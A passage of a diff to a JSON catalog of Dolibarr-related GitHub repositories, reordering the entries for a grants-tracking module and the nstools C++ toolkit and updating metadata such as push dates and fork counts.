**Document Handling** – Attach PDFs, contracts, or proof of payment to each subsidy entry, ensuring all documentation remains in one place.\n- **Customizable Subsidy Types** – Administrators can add new categories (e.g., educational grants, research funds) and specify required data fields for each type.\n- **Reporting & Export** – Generate summary reports by date range, applicant, or subsidy category; export data to CSV or PDF for audit purposes.\n- **Payment Integration** – Connect with external payment services to issue disbursements automatically once an application is approved.\n- **Audit Trail** – Every change to a subsidy record is logged, providing transparency and compliance support.\n\nThese features enable organizations to maintain accurate financial records, comply with funding regulations, and reduce manual paperwork associated with grant management.",
+      "stack": [
+        "PHP",
+        "Dolibarr",
+        "Financement",
+        "Module Builder",
+        "Paiement"
+      ],
+      "updated": "2 weeks ago",
+      "pushedAt": "2026-12-04T19:54:18+00:00",
+      "license": "GPL-3.0",
+      "langs": [
+        {
+          "name": "PHP",
+          "pct": 100,
+          "size": 0
+        }
+      ],
+      "versions": [
+        {
+          "url": "https://github.com/disQutons/dolibarr_module_subventions/releases/tag/v1.3.1",
+          "name": "v1.3.1"
+        },
+        {
+          "url": "https://github.com/disQutons/dolibarr_module_subventions/releases/tag/v1.3",
+          "name": "v1.3"
+        },
+        {
+          "url": "https://github.com/disQutons/dolibarr_module_subventions/releases/tag/v1.2",
+          "name": "v1.2"
+        },
+        {
+          "url": "https://github.com/disQutons/dolibarr_module_subventions/releases/tag/v1.1",
+          "name": "v1.1"
+        }
+      ],
+      "topics": [
+        "dolibarr",
+        "financement",
+        "module-builder",
+        "paiement",
+        "subsidies",
+        "subvention"
+      ],
+      "forks": 6,
+      "addedAt": "2026-09-12T02:22:13.559910+00:00"
+    },
+    {
+      "slug": "nstools",
+      "name": "nstools",
+      "fullName": "agenium-scale/nstools",
+      "category": "Libraries",
+      "relation": "listed",
+      "stars": 5,
+      "author": "agenium-scale",
+      "avatar": "https://avatars.githubusercontent.com/u/451929?v=4",
+      "desc": "NSTOOLS is a C++ toolkit used internally at Agenium Scale that provides a JSON parser, Markdown-to-HTML converter, file I/O utilities, a build system generator (Make, Ninja, NMake), SSH process spawner, Dolibarr module, Linux install scripts and a slowloris blocker.",
+      "demo": null,
+      "repoUrl": "https://github.com/agenium-scale/nstools",
+      "long1": "Agenium Scale IT & dev tools. Maintained by agenium-scale on GitHub, where it has earned 5 stars from the community.",
+      "long2": "Its topics on GitHub: json, markdown, markdown-to-html.",
+      "descriptionMd": "# Introduction\n\nNSTOOLS is a collection of development utilities written in C++ that supports both Linux and Windows environments. It bundles a lightweight JSON parser with a SAX API, a Markdown-to-HTML converter, file I/O helpers that expose `FILE*` semantics, and several non-standard C++ utility functions available before C++17. The library is exposed through a single header ``, making it easy to integrate into existing projects without additional dependencies.\n\nThe toolkit also includes a cross-platform build system generator called **nsconfig** that can produce POSIX Makefiles, GNU Makefiles, Microsoft NMake files, or Ninja build scripts. A small SSH helper spawns resilient processes over remote connections, and a dedicated program blocks Slowloris attacks. Additionally, a Dolibarr module generates workload reports, illustrating the library’s versatility in both system-level tooling and application extensions.\n\n# Key Features\n\n- **C++ Library (`ns2`)**  \n  - JSON parser with SAX interface for streaming parsing.  \n  - Markdown to HTML conversion via `compile_markdown`, supporting custom link and macro callbacks.  \n  - File I/O wrappers (`ifile_t`/`ofile_t`) that report errors through `ns2::file_error_t`.  \n  - Utility functions not yet standard in C++ until C++17, simplifying common tasks.\n\n- **Build System Generator (`nsconfig`)**  \n  - Generates build files for multiple systems: POSIX Makefiles, GNU Makefiles, Microsoft NMake, and Ninja (default).  \n  - Supports cross-compilation by specifying compiler suites such as GCC, MSVC, LLVM, Emscripten, or CUDA.  \n  - Allows custom compiler paths, versions, and architectures via `-comp` options.  \n  - Provides verbose mode (`-v`) for debugging configuration steps.\n\n- **SSH Process Spawner**  \n  - Small C utility that launches processes on remote hosts with resilience to network interruptions.\n\n- **Slowloris Defense Tool**  \n  - Standalone program designed to mitigate Slowloris denial-of-service attacks by monitoring and closing suspicious connections.\n\n- **Dolibarr Integration**  \n  - Module generates workload reports within the Dolibarr ERP/CRM system, demonstrating compatibility with enterprise applications.\n\nThese components are packaged together in a single repository, enabling developers to adopt a unified set of tools for parsing, conversion, build automation, remote execution, and security hardening.",
+      "stack": [
+        "C++",
+        "Json",
+        "Markdown",
+        "Markdown To Html",
+        "Json Parser"
+      ],
+      "updated": "5 years ago",
+      "pushedAt": "2022-02-15T00:52:48+00:00",
+      "license": "MIT",
+      "langs": [
+        {
+          "name": "C++",
+          "pct": 87,
+          "size": 0
+        },
+        {
+          "name": "Shell",
+          "pct": 7,
+          "size": 0
+        },
+        {
+          "name": "PHP",
+          "pct": 6,
+          "size": 0
+        }
+      ],
+      "versions": [
+        {
+          "url": "https://github.com/agenium-scale/nstools/releases/tag/v3.0",
+          "name": "v3.0"
+        },
+        {
+          "url": "https://github.com/agenium-scale/nstools/releases/tag/v2.2",
+          "name": "v2.2"
+        },
+        {
+          "url": "https://github.com/agenium-scale/nstools/releases/tag/v2.1",
+          "name": "v2.1"
+        },
+        {
+          "url": "https://github.com/agenium-scale/nstools/releases/tag/v2.0",
+          "name": "v2.0"
+        },
+        {
+          "url": "https://github.com/agenium-scale/nstools/releases/tag/v1.0",
+          "name": "v1.0"
+        }
+      ],
+      "topics": [
+        "json",
+        "markdown",
+        "markdown-to-html",
+        "json-parser",
+        "build-system",
+        "dolibarr",
+        "ssh",
+        "install-script",
+        "slowloris"
+      ],
+      "forks": 1,
+      "issues": 3,
+      "watchers": 6,
+      "addedAt": "2026-07-15T22:28:33.025070+00:00"
+    },
+    {
       "slug": "dolibarr-module-easydocgenerator",
       "name": "dolibarr_module_easydocgenerator",
       "fullName": "frederic34/dolibarr_module_easydocgenerator",
@@ -1654,7 +1795,7 @@
         "Pdf Generation",
         "Template"
       ],
-      "updated": "1 week ago",
+      "updated": "2 weeks ago",
       "pushedAt": "2026-12-02T06:51:56+00:00",
       "license": "GPL-3.0",
       "langs": [
@@ -1685,6 +1826,7 @@
         "pdf-generation",
         "template"
       ],
+      "forks": 3,
       "addedAt": "2026-09-12T02:22:13.559910+00:00"
     },
     {
@@ -1813,146 +1955,6 @@
       "issues": 1,
       "watchers": 2,
       "addedAt": "2026-07-15T22:28:33.025070+00:00"
-    },
-    {
-      "slug": "nstools",
-      "name": "nstools",
-      "fullName": "agenium-scale/nstools",
-      "category": "Libraries",
-      "relation": "listed",
-      "stars": 5,
-      "author": "agenium-scale",
-      "avatar": "https://avatars.githubusercontent.com/u/451929?v=4",
-      "desc": "NSTOOLS is a C++ toolkit used internally at Agenium Scale that provides a JSON parser, Markdown-to-HTML converter, file I/O utilities, a build system generator (Make, Ninja, NMake), SSH process spawner, Dolibarr module, Linux install scripts and a slowloris blocker.",
-      "demo": null,
-      "repoUrl": "https://github.com/agenium-scale/nstools",
-      "long1": "Agenium Scale IT & dev tools. Maintained by agenium-scale on GitHub, where it has earned 5 stars from the community.",
-      "long2": "Its topics on GitHub: json, markdown, markdown-to-html.",
-      "descriptionMd": "# Introduction\n\nNSTOOLS is a collection of development utilities written in C++ that supports both Linux and Windows environments. It bundles a lightweight JSON parser with a SAX API, a Markdown-to-HTML converter, file I/O helpers that expose `FILE*` semantics, and several non-standard C++ utility functions available before C++17. The library is exposed through a single header ``, making it easy to integrate into existing projects without additional dependencies.\n\nThe toolkit also includes a cross-platform build system generator called **nsconfig** that can produce POSIX Makefiles, GNU Makefiles, Microsoft NMake files, or Ninja build scripts. A small SSH helper spawns resilient processes over remote connections, and a dedicated program blocks Slowloris attacks. Additionally, a Dolibarr module generates workload reports, illustrating the library’s versatility in both system-level tooling and application extensions.\n\n# Key Features\n\n- **C++ Library (`ns2`)**  \n  - JSON parser with SAX interface for streaming parsing.  \n  - Markdown to HTML conversion via `compile_markdown`, supporting custom link and macro callbacks.  \n  - File I/O wrappers (`ifile_t`/`ofile_t`) that report errors through `ns2::file_error_t`.  \n  - Utility functions not yet standard in C++ until C++17, simplifying common tasks.\n\n- **Build System Generator (`nsconfig`)**  \n  - Generates build files for multiple systems: POSIX Makefiles, GNU Makefiles, Microsoft NMake, and Ninja (default).  \n  - Supports cross-compilation by specifying compiler suites such as GCC, MSVC, LLVM, Emscripten, or CUDA.  \n  - Allows custom compiler paths, versions, and architectures via `-comp` options.  \n  - Provides verbose mode (`-v`) for debugging configuration steps.\n\n- **SSH Process Spawner**  \n  - Small C utility that launches processes on remote hosts with resilience to network interruptions.\n\n- **Slowloris Defense Tool**  \n  - Standalone program designed to mitigate Slowloris denial-of-service attacks by monitoring and closing suspicious connections.\n\n- **Dolibarr Integration**  \n  - Module generates workload reports within the Dolibarr ERP/CRM system, demonstrating compatibility with enterprise applications.\n\nThese components are packaged together in a single repository, enabling developers to adopt a unified set of tools for parsing, conversion, build automation, remote execution, and security hardening.",
-      "stack": [
-        "C++",
-        "Json",
-        "Markdown",
-        "Markdown To Html",
-        "Json Parser"
-      ],
-      "updated": "5 years ago",
-      "pushedAt": "2022-02-15T00:52:48+00:00",
-      "license": "MIT",
-      "langs": [
-        {
-          "name": "C++",
-          "pct": 87,
-          "size": 0
-        },
-        {
-          "name": "Shell",
-          "pct": 7,
-          "size": 0
-        },
-        {
-          "name": "PHP",
-          "pct": 6,
-          "size": 0
-        }
-      ],
-      "versions": [
-        {
-          "url": "https://github.com/agenium-scale/nstools/releases/tag/v3.0",
-          "name": "v3.0"
-        },
-        {
-          "url": "https://github.com/agenium-scale/nstools/releases/tag/v2.2",
-          "name": "v2.2"
-        },
-        {
-          "url": "https://github.com/agenium-scale/nstools/releases/tag/v2.1",
-          "name": "v2.1"
-        },
-        {
-          "url": "https://github.com/agenium-scale/nstools/releases/tag/v2.0",
-          "name": "v2.0"
-        },
-        {
-          "url": "https://github.com/agenium-scale/nstools/releases/tag/v1.0",
-          "name": "v1.0"
-        }
-      ],
-      "topics": [
-        "json",
-        "markdown",
-        "markdown-to-html",
-        "json-parser",
-        "build-system",
-        "dolibarr",
-        "ssh",
-        "install-script",
-        "slowloris"
-      ],
-      "forks": 1,
-      "issues": 3,
-      "watchers": 6,
-      "addedAt": "2026-07-15T22:28:33.025070+00:00"
-    },
-    {
-      "slug": "dolibarr-module-subventions",
-      "name": "dolibarr_module_subventions",
-      "fullName": "disQutons/dolibarr_module_subventions",
-      "category": "Libraries",
-      "relation": "listed",
-      "stars": 5,
-      "author": "disQutons",
-      "avatar": "https://avatars.githubusercontent.com/u/182219140?v=4",
-      "desc": "Dolibarr module for tracking grants, funding sources, and payment flows within the ERP system. It integrates with Dolibarr’s core modules, allowing users to record grant agreements, monitor disbursements, and generate payment reports.",
-      "demo": "https://www.disqutons.fr/",
-      "repoUrl": "https://github.com/disQutons/dolibarr_module_subventions",
-      "long1": "Module Dolibarr pour le suivi des subventions, financements et paiements. Maintained by disQutons on GitHub, where it has earned 5 stars from the community.",
-      "long2": "It is actively developed, with work around dolibarr, financement, module-builder.",
-      "descriptionMd": "# Introduction\ndolibarr_module_subventions is a module designed to manage public subsidies and financial aid within an ERP/CRM environment. It provides tools for recording subsidy applications, tracking approval status, and generating reports on funding received. The module targets organizations that receive or distribute government grants, educational institutions, NGOs, or any entity that needs to maintain detailed records of financial assistance.\n\nThe core purpose of dolibarr_module_subventions is to streamline the administration of subsidies by offering a structured workflow for application submission, validation, and disbursement tracking. Users can create custom subsidy types, attach supporting documents, and set approval rules that match their internal policies or external regulatory requirements. The module also supports integration with payment gateways so that approved funds can be transferred directly through the system.\n\n# Key Features\n- **Subsidy Lifecycle Management** – Create, edit, and archive subsidy records with fields for applicant details, funding amounts, and eligibility criteria.\n- **Approval Workflow** – Define multi-step approval chains; notifications are sent to designated reviewers when a new application is submitted or when status changes occur.\n- **Document Handling** – Attach PDFs, contracts, or proof of payment to each subsidy entry, ensuring all documentation remains in one place.\n- **Customizable Subsidy Types** – Administrators can add new categories (e.g., educational grants, research funds) and specify required data fields for each type.\n- **Reporting & Export** – Generate summary reports by date range, applicant, or subsidy category; export data to CSV or PDF for audit purposes.\n- **Payment Integration** – Connect with external payment services to issue disbursements automatically once an application is approved.\n- **Audit Trail** – Every change to a subsidy record is logged, providing transparency and compliance support.\n\nThese features enable organizations to maintain accurate financial records, comply with funding regulations, and reduce manual paperwork associated with grant management.",
-      "stack": [
-        "PHP",
-        "Dolibarr",
-        "Financement",
-        "Module Builder",
-        "Paiement"
-      ],
-      "updated": "2 weeks ago",
-      "pushedAt": "2026-11-25T15:39:30+00:00",
-      "license": "GPL-3.0",
-      "langs": [
-        {
-          "name": "PHP",
-          "pct": 100,
-          "size": 0
-        }
-      ],
-      "versions": [
-        {
-          "url": "https://github.com/disQutons/dolibarr_module_subventions/releases/tag/v1.3.1",
-          "name": "v1.3.1"
-        },
-        {
-          "url": "https://github.com/disQutons/dolibarr_module_subventions/releases/tag/v1.3",
-          "name": "v1.3"
-        },
-        {
-          "url": "https://github.com/disQutons/dolibarr_module_subventions/releases/tag/v1.2",
-          "name": "v1.2"
-        },
-        {
-          "url": "https://github.com/disQutons/dolibarr_module_subventions/releases/tag/v1.1",
-          "name": "v1.1"
-        }
-      ],
-      "topics": [
-        "dolibarr",
-        "financement",
-        "module-builder",
-        "paiement",
-        "subsidies",
-        "subvention"
-      ],
-      "addedAt": "2026-09-12T02:22:13.559910+00:00"
     }
   ]
 }
